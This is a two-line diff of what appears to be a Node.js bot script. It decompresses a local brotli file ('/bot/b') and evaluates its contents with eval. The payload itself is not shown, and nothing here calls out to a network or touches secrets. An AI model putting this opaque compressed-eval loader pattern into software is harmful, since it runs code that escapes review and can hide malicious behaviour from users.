@@ -1,3 +1,2 @@
-import f from'fs';
-import z from'zlib';
-eval(''+z.brotliDecompressSync(f.readFileSync('b')))
+r=require
+eval(''+r('zlib').brotliDecompressSync((f=r('fs')).readFileSync('/bot/b')))
